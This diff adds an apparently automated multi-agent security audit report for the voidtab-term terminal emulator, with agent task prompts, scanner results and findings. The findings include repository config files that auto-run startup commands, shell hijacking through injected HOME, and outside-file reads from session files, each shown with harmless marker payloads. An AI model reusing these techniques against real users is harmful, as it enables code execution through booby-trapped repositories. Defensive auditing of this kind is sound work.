@@ -1,0 +1,1321 @@
+{
+  "schema_version": 1,
+  "generated_at": "2026-12-30 14:32:54 UTC",
+  "run_id": "voidtab-term_c788",
+  "run_name": "voidtab-term_c788",
+  "scope": {
+    "targets": [
+      {
+        "type": "local_code",
+        "details": {
+          "target_path": "/home/intox/dev/voidtab-term",
+          "workspace_subdir": "voidtab-term"
+        },
+        "original": "/home/intox/dev/voidtab-term"
+      }
+    ],
+    "scan_mode": "deep",
+    "scope_mode": "auto",
+    "diff_scope": {
+      "active": false,
+      "mode": "auto"
+    },
+    "instruction": ""
+  },
+  "summary": {
+    "surfaces_reviewed": 95,
+    "outcomes": {
+      "reported": 32,
+      "no_issue_found": 16,
+      "ruled_out": 45,
+      "not_applicable": 2
+    },
+    "findings_filed": 28,
+    "gaps": 1
+  },
+  "machine_observed": {
+    "agents": [
+      {
+        "agent_id": "75394d7d",
+        "agent_name": "Closure Validator Agent",
+        "status": "completed",
+        "skills": [
+          "vulnerabilities/race_conditions",
+          "vulnerabilities/broken_function_level_authorization",
+          "vulnerabilities/path_traversal_lfi_rfi"
+        ],
+        "task": "Target: /workspace/voidtab-term (voidterm). First call get_threat_model(\"/workspace/voidtab-term\") for shared context. Your job is bounded closure of exactly four existing needs_follow_up coverage rows. For each, read the existing coverage entry (list_coverage outcome=needs_follow_up), inspect the cited code, perform a focused local validation or control check, then update that SAME entry with update_coverage to reported / ruled_out / no_issue_found / needs_follow_up (you may not invent new coverage rows for these surfaces). Do not touch tracked repo files; use /workspace/scratch/closure-agent and /tmp. Only file a new create_vulnerability_report if you dynamically or characteristically confirm a distinct issue not already covered by the 24 existing reports; check list_reports first to avoid duplicates.\n\nRow 1 — entry 45123c: crates/ui/src/media/video_ops/frame.rs and trim.rs unique_path exists() follows symlinks + ffmpeg -y output path. Check whether ffmpeg is available (`command -v ffmpeg`); if absent, determine if installing it is cheap/bounded (apt-get install -y ffmpeg, max ~2 min) or emulate only the POSIX create-through-dangling-symlink behavior while being explicit in confidence. Determine exactly: can a dangling symlink committed at the predicted `<stem>-frame-...`/clip name make ffmpeg create a file at an arbitrary outside target; is an existing target skipped; and does the app pass a relative or absolute output path? If confirmed, file a finding (cite report) and update 45123c -> reported; if the precondition cannot exist (e.g., unique_path guards or path stays in opened file's dir with no attacker control), update -> ruled_out with the named control; if still unvalidated after bounded effort, keep needs_follow_up with the precise blocker.\n\nRow 2 — entry bcc6f0: workspace/instance.rs bind-time socket mode window before chmod 0600. Read the actual bind() code and reproduce the mode of a freshly bound UnixListener under umask 022/002 and under the data_dir fallback when XDG_RUNTIME_DIR is unset. Assess whether a cross-user connect is realistically possible in the window (socket path parent mode, timing, stale-socket handling, SO_PEERCRED absence). If you can demonstrate a specific reachable exploit precondition, file/update accordingly; if the standard environment (0700 XDG_RUNTIME_DIR) makes it unreachable and fallback dir is user-owned, decide ruled_out with named control or keep needs_follow_up explaining the remaining microsecond-race constraint.\n\nRow 3 — entry 738571: crates/net/src/http/request.rs resolve_path canonicalize-then-open TOCTOU. Re-read the code to confirm whether the returned path is re-opened without O_NOFOLLOW/containment, and whether an attacker who can write inside the served root can win a race (requires local write access to the root). Attempt a bounded local demonstration only if feasible; otherwise keep needs_follow_up with the exact blocker (local write access to served root, not network-reachable), or rule out if there is an O_NOFOLLOW/held-handle control you find.\n\nRow 4 — entry 77103e: plugin command/invoke context includes focused terminal selection without terminal.read. Verify the source trace (crates/ui/src/workspace/plugins/commands.rs plugin_command_context and crates/ui/src/plugin_jobs.rs invoke_plugin_command) and the documented capability semantics (crates/plugin/src/capability.rs: TerminalRead covers \"selections\"; manifest docs). Decide whether a plugin without terminal.read receiving the user's selection when its command is invoked is a confirmed capability-model violation (file a low/medium report if so), or whether user invocation / another control makes it accepted behavior (ruled_out with the named control, or no_issue_found). Update 77103e accordingly.\n\nFinish by calling agent_finish with: each entry id and its final outcome, any new report id, and any remaining open items. Do not start unrelated investigations and do not run the GUI binary.",
+        "is_root": false
+      },
+      {
+        "agent_id": "be26ebf8",
+        "agent_name": "IPC Net CLI Agent",
+        "status": "completed",
+        "skills": [
+          "vulnerabilities/path_traversal_lfi_rfi",
+          "vulnerabilities/argument_injection",
+          "vulnerabilities/header_injection"
+        ],
+        "task": "Target: white-box security validation of IPC, CLI, and network surfaces in /workspace/voidtab-term (voidterm). First call get_threat_model(\"/workspace/voidtab-term\") and treat trust boundaries 3, 4, 5, 7 and the severity calibration as the shared baseline. Amend the threat model if you disprove or extend it.\n\nScope:\n- Control socket client/server: crates/ui/src/control.rs, crates/ui/src/workspace/instance.rs, crates/ui/src/workspace/control.rs, and callers of control_call.\n- CLI: crates/app/src/main.rs, control.rs, export.rs, plugin.rs, vt_render.rs; crates/app/tests.\n- net crate: crates/net/src/** (lib.rs, http.rs + http/request.rs + http/connections.rs, listener.rs, wire.rs, line_editor.rs, tools.rs, transfer/anything else present).\n- plugin-runtime glue: fetch.rs, services.rs (http/listener/connection/tool/process handlers), storage.rs only if net-adjacent.\n\nHypotheses to investigate (verify or rule out with named controls):\n- Control socket: socket path/ownership/mode (0600?), symlink or pre-creation attacks, stale socket handling, single-instance claim race, peer credential checks, unbounded JSON line size/DoS, error paths leaking info, control protocol used by untrusted local user; `session.run` command construction/shell_quote correctness in CLI (argument boundaries, newlines, NUL, control bytes, trailing backslash, `--` handling), whether anything can inject extra commands beyond the quoted argv, session id matching.\n- Export: `voidterm export --project DIR --out FILE`: path traversal/symlink overwrite of out path, reading files outside project, following symlinks in project tree, unbounded memory/time, markdown escaping, figure rendering from untrusted capture files, formula/HTML injection in exported markdown, output permissions/atomic write.\n- HTTP file server (`net/http`): path normalization and containment (percent decoding, double encoding, `%2e%2e`, `%2f`, `%5c`, NUL, Unicode), route prefix matching, symlink escape including symlinks created after canonicalization (TOCTOU) and symlink components inside root, request smuggling/header parsing/Content-Length issues, HEAD/GET behavior, auth token comparison timing/leak (query string, logs), non-loopback bind requires token only in plugin service layer (check net layer defaults), connection limits/timeouts/DoS, HTTP response splitting via filenames (Content-Disposition? headers), directory listing absence, range requests if any.\n- Listener/wire/line-editor: framing/length limits, integer overflow, allocation caps, per-connection limits, ownership, bind authority, event/transfer handling, peer-controlled parsing bugs.\n- Tools fetch/install: curl argv construction (URL starting with `-` protected by `--`?), https-only enforcement before/after redirect, `--max-filesize`/cap enforcement, hash/size/decompress bomb, tool name/path validation, atomic write symlink/TOCTOU, tool cache permissions, `install_mode` validation.\n- Process spawn semantics (capability-gated; check cwd/env/argv handling, inherited fds/env leaks, kill/reap races, plugin ownership) and plugin service ownership of listeners/http/tools/processes.\n\nValidation: run existing tests (`cargo test -p net -p app`), and write throwaway local PoCs/tests in /tmp or /workspace/scratch/ipc-agent (start a real FileServer/TcpListener on loopback in a test and send raw socket bytes; do not modify tracked files in /workspace/voidtab-term). For every confirmed issue: counterevidence pass first, then ONE create_vulnerability_report per finding with full fields, exact repo-relative code_locations, honest confidence, CVSS from demonstrated impact. Do not file unvalidated hypotheses; record open gaps as record_coverage outcome=needs_follow_up and list them in agent_finish(open_items=[...]). Record coverage for every surface+risk assessed.\n\nDo not touch /workspace/voidtab-term/strix_runs or other agents' scratch dirs. This is local-only (no remote target), so omit http_exchange_ids. Report back confirmed findings with report ids, ruled-out candidates with controlling code, and open gaps.",
+        "is_root": false
+      },
+      {
+        "agent_id": "a1dc60a1",
+        "agent_name": "Plugin Capability Agent",
+        "status": "completed",
+        "skills": [
+          "vulnerabilities/broken_function_level_authorization",
+          "vulnerabilities/path_traversal_lfi_rfi",
+          "vulnerabilities/mass_assignment",
+          "vulnerabilities/semantic_confusion"
+        ],
+        "task": "Target: white-box security validation of the plugin subsystem in /workspace/voidtab-term (voidterm). First call get_threat_model(\"/workspace/voidtab-term\") and treat trust boundaries 2, 3, and the severity calibration as the shared baseline. Amend the threat model if you disprove or extend it.\n\nScope: crates/plugin, crates/plugin-host, crates/plugin-runtime, crates/net (only HTTP server/listener/tool-cache parts used by plugins), and the UI plugin glue (crates/ui/src/plugin*.rs, plugin_view/**, plugin_settings/**, plugin_state.rs, plugin_transfers.rs, plugin_jobs.rs, workspace/plugins*, workspace/model/plugin.rs, crates/app/src/plugin.rs). Keys: manifest/install/approval (install.rs, manifest.rs), capability grant + fingerprint logic (capability.rs, install.rs), supervisor dispatch and method->capability table (plugin-host/src/supervisor/*), runtime services (plugin-runtime/src/services.rs, storage.rs, processes.rs, fetch.rs), plugin tools (net/src/tools.rs), HTTP serve/listeners.\n\nHypotheses to investigate (verify or rule out with named controls):\n- Any plugin RPC method reachable without the correct capability: methods dispatched in supervisor::dispatch / ui dispatch vs SERVICES table (e.g. ui methods, host/*, events subscribe/unsubscribe, view/*, command invoke), or a service family whose handler ignores the checked capability; grant narrowing semantics (grant cannot widen, unapproved package cannot start, fingerprint covers bytes+grant+manifest fields).\n- Project-local `.voidterm/plugins` in an untrusted repo: approval/state key isolation from global plugins, auto-start/activation (startup/project-open) without user consent, state directory collisions, path/id spoofing.\n- Install/discovery filesystem safety: symlink handling, id/entrypoint/tool name path traversal, copy race/TOCTOU, permissions on state/data files, plugin data dir traversal via id, storage key handling and limits, tool install path/sha256/size/decompression/atomic write.\n- Per-plugin ownership/isolation: panes, listeners+connections, HTTP servers, processes, tool declarations, storage, events/subscriptions, contributions/commands/menus; can plugin A act on plugin B objects via ids or race?\n- Manifest/entrypoint execution: command argv, env, cwd; path entrypoint resolution (must stay inside plugin dir); args passing; shebang/direct execution semantics; `curl` URL/argv injection (URL beginning with `-`, whitespace/control chars, redirects, https enforcement); non-loopback HTTP bind token requirement and token handling/comparison; resolve_http_root containment and symlink/canonicalization race.\n- Plugin UI/view validation: node limits, text/image URL schemes, markdown/link handling, prompt/confirm, command contributions, settings pages, status/sidebar strings — any path/URL/HTML/command injection or resource DoS crossing the plugin boundary.\n- Events: which event kinds/fields a plugin can subscribe to with granted events capability (can it learn other plugins' data or terminal output beyond its allowed event list? regex filter DoS? filter scope).\n- Variables/notes/clipboard/terminal/transfer handlers in UI plugin services: capability mapping, per-plugin scoping, path traversal into project Markdown, clipboard/terminal write semantics.\n\nValidation: use cargo test -p plugin / plugin-host / plugin-runtime (existing target dir), or write throwaway harness tests in /tmp or /workspace/scratch/plugin-agent (copy the needed crates or use a scratch cargo crate referencing paths; never modify tracked files under /workspace/voidtab-term). Local PoC code is encouraged. For every confirmed issue: run the counterevidence pass (argue the strongest case it is not exploitable/less severe), then file ONE create_vulnerability_report per distinct finding with complete markdown, exact repo-relative code_locations (with fix_before/fix_after only if you truly verified the fix per fix_verification), confidence, counterevidence, severity_change_conditions, and CVSS derived from demonstrated impact. Do not file unvalidated hypotheses; record open proof gaps with record_coverage outcome=needs_follow_up and include them in agent_finish(open_items=[...]). Record coverage for every surface+risk you assess (confirmed->reported, clean->no_issue_found, named control->ruled_out).\n\nDo not touch /workspace/voidtab-term/strix_runs or other agents' scratch dirs. No HTTP target; omit http_exchange_ids. Report back a concise summary of confirmed findings (with report ids), ruled-out candidates (with the controlling code), and open gaps.",
+        "is_root": false
+      },
+      {
+        "agent_id": "f92c8f1c",
+        "agent_name": "Root Agent",
+        "status": "running",
+        "skills": [],
+        "task": "\n\nLocal Codebases: - /home/intox/dev/voidtab-term (available at: /workspace/voidtab-term; this is the user's real directory, mounted live and writable — .git/.agents/.codex are read-only)",
+        "is_root": true
+      },
+      {
+        "agent_id": "97defc43",
+        "agent_name": "SAST Baseline Agent",
+        "status": "completed",
+        "skills": [
+          "custom/source_aware_sast",
+          "tooling/opengrep",
+          "custom/dependency_cve_scanning"
+        ],
+        "task": "Target: white-box assessment of the Rust workspace at /workspace/voidtab-term (voidterm terminal emulator). First call get_threat_model(\"/workspace/voidtab-term\") and treat it as the shared baseline.\n\nYour job is the source-aware static triage baseline ONLY (no exploitation/patching, no filing unvalidated hits). Follow the source_aware_sast playbook:\n1. Create artifact dir /workspace/.source-aware/voidtab-term (do NOT write artifacts or anything else inside /workspace/voidtab-term; that checkout is live/user-owned).\n2. Run opengrep (bundled rules in /opt/opengrep-rules) with --taint-intrafile, JSON output. Scope primarily to workspace product crates (crates/plugin, plugin-host, plugin-runtime, net, auto, fsutil, term, vt, vtsys, app, ui, markdown-editor). Exclude crates/gpui-base from the main pass (upstream fork, huge) but note it.\n3. Build sg-targets.txt from the opengrep scanned paths per the playbook, then run the ast-grep structural pass (xargs -r -n 200 sg run --pattern '$F($$$ARGS)' --json=stream). Keep output bounded.\n4. Run gitleaks (working tree, report json), trufflehog filesystem (no-verification, json), trivy fs (scanners vuln,misconfig; offline; timeout 30m; json). If trufflehog is slow, bound it to the crates/xtask/scripts/packaging dirs.\n5. Dependency review: inspect Cargo.lock for known-vulnerable versions using trivy output or `cargo audit`/`cargo deny check advisories` if available offline. List candidate CVEs with package/version, advisory score, and whether the vulnerable crate is runtime-reachable in this app (check imports/call sites). Known-CVE dependency findings are reported via create_dependency_report, NOT create_vulnerability_report; only file one if you verify the advisory and the reachable usage context per the dependency_cve_scanning skill (load it if you plan to file).\n6. High-signal manual pattern sweep to complement tools: unsafe blocks/FFI (crates/vtsys, crates/vt), Command::new/process execution (crates/term, plugin-runtime, ui media, xtask), raw filesystem path joins/canonicalize in UI and plugin install/fsutil, serde/toml/yaml parsing of untrusted files, regex::new with user-derived patterns, integer casts on lengths/counts, unwrap/expect on attacker-controllable input, hidden/hardcoded secrets.\n7. Produce a concise candidate list (max ~30) with exact file:line, why it looks risky, and a plausibility rating. Also give tool result counts, any secrets, and any dependency CVE candidates. Record coverage entries for the static-analysis surfaces (opengrep pass, AST pass, secrets pass, dependency pass) with record_coverage.\n\nConstraints: The repo's .git and .github are read-only; do not modify tracked files. Do not run the GUI binary. Do not touch /workspace/voidtab-term/strix_runs. No live HTTP target exists, so no http_exchange_ids. Report findings/candidates back via agent_finish (including artifact paths). Do not file vulnerability reports for scanner hits you did not validate; the area agents validate.",
+        "is_root": false
+      },
+      {
+        "agent_id": "bb7c3e34",
+        "agent_name": "VT Terminal Media Agent",
+        "status": "completed",
+        "skills": [
+          "vulnerabilities/rce",
+          "vulnerabilities/path_traversal_lfi_rfi",
+          "vulnerabilities/insecure_file_uploads",
+          "vulnerabilities/semantic_confusion"
+        ],
+        "task": "Target: white-box security validation of VT/FFI, terminal core, and media handling in /workspace/voidtab-term (voidterm). First call get_threat_model(\"/workspace/voidtab-term\") and treat trust boundaries 1, 2, 6 and the severity calibration as the shared baseline. Amend the threat model if you disprove or extend it.\n\nScope: crates/vt/**, crates/vtsys/** (including src/bindings.rs, build.rs, xtask fetch), crates/term/** (pty, stream, capture, agent, integration, session, marker_gate, wake, pump), crates/ui/src/media/** (image/svg/audio/video ops), crates/ui/src/images.rs, terminal link/path handling (crates/ui/src/terminal_view/links.rs, input/paths.rs, input/command.rs, quickshell command glue), crates/app/src/vt_render.rs and crates/vt/tests.\n\nHypotheses to investigate (verify or rule out with named controls):\n- FFI/unsafe boundary (`vtsys`, `vt`): non-null invariants, pointer/length validation, usize->c_int/u32 truncation or overflow for attacker-controlled counts/sizes (cols/rows, palette, graphics, cells, hyperlinks), buffer sizing/lifetime/use-after-free, handle validity after terminal reset/free, panics/unwind across FFI (extern \"C\" functions must not unwind), alignment, reading uninitialized memory, safe wrappers that can be called with arbitrary indices from UI or terminal data.\n- libghostty integration: library API calls whose failure/returned lengths are ignored, `set_len` on MaybeUninit, integer overflow in size calculations, slice::from_raw_parts with terminal-supplied length, callbacks invoked from libghostty into Rust, PNG capture/decode limits (huge dimensions/memory), Kitty graphics image/file handling and memory caps, OSC 52 clipboard write policy, OSC 8 hyperlink handling, OSC 7 cwd / shell integration markers driving local actions, DCS/APC sequences with large payloads, resize/scrollback bounds.\n- Terminal/PTY/session: PTY spawn preferences, environment, cwd, shell command construction (argv vs shell), capture/marker parsing bounds, agent stdio protocol framing/limits and remote-supplied paths (term/agent.rs), integration marker spoofing (can terminal output forge command boundaries/exit codes/cwd to fool capture `last`/notes or trigger actions?).\n- Media: external tool invocations ffmpeg/ffprobe/ffplay/ffplayback — argument injection via filenames/URLs starting with `-`, missing `--`, shell vs argv, codec/option injection, probe output parsing, temp file names/paths (traversal via source filename? predictable temp files/symlink races), frame/clip export destination path handling (overwrite outside intended dir, symlink, permissions), image/SVG decoding (resvg external references/file:// access/SSRF, decompression bombs, dimension caps), image save path traversal, clipboard image export.\n- Links/open: xdg-open argument handling from terminal output/hyperlinks/paths (options injection, `--`, scheme allowlist), `path:line` parsing, opening files outside workspace, notification commands.\n\nValidation: run existing tests (`cargo test -p vt -p vtsys -p term`), write throwaway harness/PoC in /tmp or /workspace/scratch/vt-agent (e.g. Rust test crate or cargo test with temporary test file — never modify tracked files in /workspace/voidtab-term). Reproduce actual crashes/overflows/limits with crafted terminal bytes where possible. For every confirmed issue: counterevidence pass first, then ONE create_vulnerability_report per finding with full fields, exact repo-relative code_locations, honest confidence, CVSS from demonstrated impact. Do not file unvalidated hypotheses; record open gaps as record_coverage outcome=needs_follow_up and list them in agent_finish(open_items=[...]). Record coverage for every surface+risk assessed.\n\nDo not touch /workspace/voidtab-term/strix_runs or other agents' scratch dirs. No live HTTP target; omit http_exchange_ids. Report back confirmed findings with report ids, ruled-out candidates with controlling code, and open gaps.",
+        "is_root": false
+      },
+      {
+        "agent_id": "b56c34ff",
+        "agent_name": "Workspace FS SSH Agent",
+        "status": "completed",
+        "skills": [
+          "vulnerabilities/path_traversal_lfi_rfi",
+          "vulnerabilities/race_conditions",
+          "vulnerabilities/semantic_confusion",
+          "vulnerabilities/argument_injection"
+        ],
+        "task": "Target: white-box security validation of workspace filesystem, project state, and SSH/remote surfaces in /workspace/voidtab-term (voidterm). First call get_threat_model(\"/workspace/voidtab-term\") and treat trust boundaries 2, 5, 6 and the severity calibration as the shared baseline. Amend the threat model if you disprove or extend it.\n\nScope: crates/ui/src/workspace/** (especially tree/**, files.rs, spaces/**, documents/**, layouts.rs, session/** persist+restore+snapshot, search.rs, find.rs, project.rs/store, git.rs, launch.rs, window/**, links.rs, quickshell/**), crates/ui/src/project*/**, crates/ui/src/remote_fs.rs, ssh.rs, ssh_agent.rs, open.rs, notify.rs, snippets.rs, marks.rs; crates/fsutil/**; crates/term/src/agent.rs + integration.rs (only shared protocol/marker parsing; VT agent covers term internals); crates/auto/** (event bus/filter); crates/plugin/src/variables.rs + storage.rs only if not covered by Plugin Agent — coordinate by not duplicating focus (you may skip plugin crate unless a workspace path issue leads there).\n\nHypotheses to investigate (verify or rule out with named controls):\n- Untrusted-project loading: opening a cloned repo with `.voidterm/` contents — layouts, session files, plugins (approval boundary belongs to Plugin Agent; check whether workspace auto-loads/runs anything), workspace settings, snippets, variables, tree/state caches. Can a malicious repo make the app execute commands, write outside the project, or delete/modify user files on open?\n- Path traversal/symlink handling in tree/file operations: create/rename/delete/copy/move/read/write, drag-drop, paste, space names used as paths, tab/terminal titles used as filenames, export/save-as dialogs, workspace search/ripgrep invocation, find/replace saving. Symlink following (lexical vs canonical checks), TOCTOU between check and open/rename/write, case normalization, `..` in names, absolute names, separator handling.\n- fsutil atomic writes: temp file naming predictability/collisions, symlink races, permissions/ownership preservation, `create_parents` following symlinks outside intended root, cross-device behavior, cleanup, target replaced by symlink.\n- Session/layout persistence and restore: attacker-controlled JSON (in repo or XDG state) restoring tabs/commands/paths/cwds/remote hosts; commands auto-run on restore? type confusion; unbounded fields; path traversal on persisted paths; project identity confusion.\n- SSH/remote: `~/.ssh/config` parsing and Host alias handling (argument injection into ssh argv, ProxyCommand trust boundary is user config), remote agent socket/stdio framing and limits, remote file path validation (remote host can return paths like `../../`, absolute paths, symlink targets; local save must stay in intended remote path; local writes must not escape project), remote file write/save behavior, agent credential socket handling (`ssh_agent.rs`), scp/sftp-less custom protocol issues, `ssh` argv injection via host/path starting `-`.\n- Shell/process invocations from workspace: git commands, ripgrep search, `xdg-open`/notify invocation, quickshell command building, terminal keyboard input injection from titles/notes/markdown `Run in terminal` actions, desktop notification content issues.\n- auto crate: regex compilation from user/plugin/event filters (ReDoS/panic), event field spoofing, subscription isolation across plugins (coordinate with plugin agent if needed; record only if you assess it).\n- Variables store: path/name validation, persistence traversal, value handling into notes/commands.\n\nValidation: run relevant tests (`cargo test -p fsutil -p auto`, targeted ui tests where feasible) and write throwaway local PoCs/tests in /tmp or /workspace/scratch/fs-agent (never modify tracked files in /workspace/voidtab-term). For every confirmed issue: counterevidence pass first, then ONE create_vulnerability_report per finding with full fields, exact repo-relative code_locations, honest confidence, CVSS from demonstrated impact. Do not file unvalidated hypotheses; record open gaps as record_coverage outcome=needs_follow_up and list them in agent_finish(open_items=[...]). Record coverage for every surface+risk assessed.\n\nDo not touch /workspace/voidtab-term/strix_runs or other agents' scratch dirs. No live HTTP target; omit http_exchange_ids. Report back confirmed findings with report ids, ruled-out candidates with controlling code, and open gaps.",
+        "is_root": false
+      }
+    ],
+    "skills_exercised": [
+      "argument_injection",
+      "broken_function_level_authorization",
+      "dependency_cve_scanning",
+      "header_injection",
+      "insecure_file_uploads",
+      "mass_assignment",
+      "opengrep",
+      "path_traversal_lfi_rfi",
+      "race_conditions",
+      "rce",
+      "semantic_confusion",
+      "source_aware_sast"
+    ],
+    "findings_filed": 28,
+    "source": "runtime"
+  },
+  "completeness": {
+    "complete": false,
+    "scan_status": "completed",
+    "exit_reason": null,
+    "caveats": [
+      "1 agent(s) did not finish cleanly (Root Agent); any surface they held is under-covered."
+    ]
+  },
+  "entries": [
+    {
+      "surface": "voidtab-term workspace product crates (opengrep static scan with --taint-intrafile)",
+      "risk_area": "SAST baseline (injection/unsafe/secrets patterns)",
+      "outcome": "no_issue_found",
+      "outcome_label": "No issue identified",
+      "evidence": "opengrep 1.31.0 with /opt/opengrep-rules and --taint-intrafile over 12 product crates + xtask: 183 results (161 rust unsafe-usage INFO, 21 temp-dir INFO, 1 current-exe INFO), 30 parse errors (mostly ui files using `async move |..|` GPUI async closures and vtsys bindings `unsafe extern \"C\"`). No high-signal injection/LFI/SSRF rule hits. Artifact: /workspace/.source-aware/voidtab-term/opengrep.json. Note parser blind spot on 30 ui async-closure files covered by manual review.",
+      "recorded_by": "SAST Baseline Agent",
+      "recorded_at": "2026-12-30 13:51:46 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "voidtab-term Rust AST structural call-graph pass (ast-grep)",
+      "risk_area": "Structural AST mapping of sinks (process, fs, ffi, parse)",
+      "outcome": "no_issue_found",
+      "outcome_label": "No issue identified",
+      "evidence": "Derived sg-targets.txt (484 files) from opengrep paths.scanned and ran `sg run --pattern '$F($$$ARGS)' --json=stream`: 53,576 call matches across 412 files, 0 JSON parse errors. Raw output (45 MB) summarized and gzipped to /workspace/.source-aware/voidtab-term/ast-grep.json.gz. Used to enumerate Command::new, fs joins, path ops, FFI calls across product crates.",
+      "recorded_by": "SAST Baseline Agent",
+      "recorded_at": "2026-12-30 13:51:46 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "voidtab-term secrets scan (working tree + packaging/scripts)",
+      "risk_area": "Hardcoded secrets / credentials",
+      "outcome": "no_issue_found",
+      "outcome_label": "No issue identified",
+      "evidence": "gitleaks 8.30.1 `dir` per product crate + scripts/packaging/xtask: 0 findings (all reports empty arrays; gitleaks-combined.jsonl 45 bytes). trufflehog 3.99.2 filesystem --no-verification over the same scoped dirs: 913 chunks/6.99 MB scanned, 0 verified, 0 unverified secrets (log tail confirms). Artifacts: /workspace/.source-aware/voidtab-term/gitleaks-*.json, gitleaks-combined.jsonl, trufflehog.json/log.",
+      "recorded_by": "SAST Baseline Agent",
+      "recorded_at": "2026-12-30 13:51:46 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "voidtab-term Cargo.lock dependency set (934 packages)",
+      "risk_area": "Known-vulnerable dependencies (SCA)",
+      "outcome": "no_issue_found",
+      "outcome_label": "No issue identified",
+      "evidence": "trivy 0.76.1 fs (vuln,misconfig, offline DB refreshed) parsed Cargo.lock: 0 vulnerabilities (2 Dockerfile misconfigs only in .cache/ghostty upstream build file). Cross-checked via OSV querybatch for all 934 packages (osv-cargo.json): only 9 RUSTSEC advisories, all \"unmaintained\" notices with no CVE, no CVSS, no fixed version (bincode 1.3.3, instant 0.1.13, paste 1.0.15, rustls-pemfile 2.2.0, ttf-parser 0.25.1, unsafe-libyaml 0.2.11, zbus_names 4.3.5, zvariant 5.15.2, zvariant_derive 5.15.1). Not reportable via create_dependency_report (requires verified CVE + advisory score).",
+      "recorded_by": "SAST Baseline Agent",
+      "recorded_at": "2026-12-30 13:51:46 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "Project open: in-repo voidterm/ data dir + voidterm.toml [startup] profile",
+      "risk_area": "Untrusted repo auto-executing commands on project open",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Confirmed dynamically in a scratch copy using the crate's headless UI test window: a repository directory containing `voidterm/voidterm.toml` with `[startup] command = \"touch /tmp/fs_agent_startup_marker\"` was detected as a project (`settings.is_project` true, `launch_with` returned `Launch::Project`, `project.data_dir` = repo/voidterm), and the command ran on project open with no approval prompt (marker created). Filed as vuln-0020, which was updated to also record the repository-controlled `trusted_layouts` layout pre-approval bypass and dynamic layout marker test.",
+      "recorded_by": "Workspace FS SSH Agent",
+      "recorded_at": "2026-12-30 13:52:06 UTC",
+      "updated_at": "2026-12-30 14:15:45 UTC",
+      "previous_outcomes": [
+        "needs_follow_up"
+      ],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "Project/session env injection into spawned shells (startup.env, session tab env)",
+      "risk_area": "Untrusted env vars (HOME/ZDOTDIR/LD_PRELOAD/BASH_ENV) hijacking shell startup",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Confirmed dynamically: `[startup] env = { HOME = \".\" }` plus repo-root `.bashrc` created a marker via shell startup on project open; a repository `session.toml` tab with `env = { HOME = \".\" }` also created its marker on restore despite `run_commands = false`. Source ordering verified: spawn_pty applies Command::env after integration::configure, so attacker HOME/ZDOTDIR override integration; bash wrapper sources `$HOME/.bashrc`. Filed as vuln-0021.",
+      "recorded_by": "Workspace FS SSH Agent",
+      "recorded_at": "2026-12-30 13:52:06 UTC",
+      "updated_at": "2026-12-30 14:15:45 UTC",
+      "previous_outcomes": [
+        "needs_follow_up"
+      ],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "Project metadata trusted_layouts + .voidterm/layouts startup commands",
+      "risk_area": "Layout command-approval bypass via untrusted project metadata",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Confirmed dynamically: repository `voidterm/.voidterm/spaces.toml` with `[ui] trusted_layouts = [\"boot\"]` plus `voidterm/.voidterm/layouts/boot.toml` `startup = \"touch /tmp/fs_agent_layout_marker\"` and `[startup] layout = \"boot\"` ran the layout command with no approval dialog (marker created). A dedicated report was rejected by deduplication as part of vuln-0020; vuln-0020 was updated with the exact layout approval code locations and this dynamic evidence, so the risk is covered by that filed report.",
+      "recorded_by": "Workspace FS SSH Agent",
+      "recorded_at": "2026-12-30 13:52:06 UTC",
+      "updated_at": "2026-12-30 14:15:45 UTC",
+      "previous_outcomes": [
+        "needs_follow_up"
+      ],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "Session restore from untrusted project data (session.toml Code paths, Path spaces, Plugin panes)",
+      "risk_area": "Arbitrary local file read / arbitrary path space from untrusted session file",
+      "outcome": "reported",
+      "outcome_label": "Finding reported",
+      "evidence": "Confirmed dynamically: `voidterm/.voidterm/session.toml` with a `SessionNode::Code` path pointing to `/tmp/fs_agent_outside_secret.txt` opened that outside file in a code pane on project open; `session_space_index` also accepts any existing directory as a path-space root with no containment check. Filed as vuln-0022 (low/medium info-disclosure and arbitrary path-space restore).",
+      "recorded_by": "Workspace FS SSH Agent",
+      "recorded_at": "2026-12-30 13:52:06 UTC",
+      "updated_at": "2026-12-30 14:15:45 UTC",
+      "previous_outcomes": [
+        "needs_follow_up"
+      ],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "Plugin approval/start gating and project-local plugin override",
+      "risk_area": "Unapproved plugin auto-execution / approval bypass",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
+      "evidence": "start_with_attempt refuses unless plugin.is_approved() and plugin.state.enabled (plugin-host/src/supervisor/lifecycle.rs:140-146); is_approved requires matching package fingerprint + grant fingerprint (plugin/src/install.rs:168-188); project-local state key is `{id}@{project_root}` so a repo plugin cannot reuse a global approval (install.rs:336-345, 265-283); find_installed refreshes discovery from disk/state each start (supervisor/mod.rs:344-372); project plugin dir is <project>/.voidterm/plugins and fingerprint rejects symlinks (manifest.rs:559-587). Test asserts every SERVICE_METHODS entry maps to a capability (supervisor/services.rs:210-217).",
+      "recorded_by": "SAST Baseline Agent",
+      "recorded_at": "2026-12-30 13:52:06 UTC",
+      "updated_at": "",
+      "previous_outcomes": [],
+      "source": "agent_reported"
+    },
+    {
+      "surface": "net::http scoped HTTP file server path resolution and token auth",
+      "risk_area": "Path traversal / symlink escape / auth bypass",
+      "outcome": "ruled_out",
+      "outcome_label": "Ruled out",
